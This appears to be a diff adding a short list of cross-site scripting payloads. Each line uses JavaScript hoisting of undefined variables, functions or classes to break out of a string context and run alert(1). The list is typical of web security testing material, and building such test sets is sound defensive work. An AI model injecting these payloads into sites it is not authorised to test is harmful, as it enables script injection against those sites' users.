@@ -1,0 +1,8 @@
+<script>eval(myUndefVar);var inject="INJECTION_STARTS_HERE";var myUndefVar;alert(1);//";</script>
+<script>myUndefFunction(13,37);var inject="INJECTION_STARTS_HERE";function myUndefFunction(){};alert(1);//";</script>
+<script>var myUndefObject = new myUndefClass();var inject="INJECTION_STARTS_HERE";function myUndefClass(){};alert(1);//";</script>
+<script>$(document).ready(function(){var inject="INJECTION_STARTS_HERE";});function $(){return{ready:()=>0}};alert(1);(function(){"";});</script>
+<script>undef01.undef02("INJECTION"+alert(1));function undef01(){}//");</script>
+<script>undef01['undef02','INJECTION'+alert(1)];function undef01(){};//'];</script>
+<script type="module">undef01.undef02.undef03.undef04.undef05();var inject = "INJECTION";import "data:text/jscript,alert(1)"//";</script>
+<script>var x=atob("dXNlbGVzcyBjYWxsIG9mIG5hdGl2ZSBmdW5jdGlvbiAh");undef01.undef02();var inject = "INJECTION";function atob(){alert(1);}//";</script>
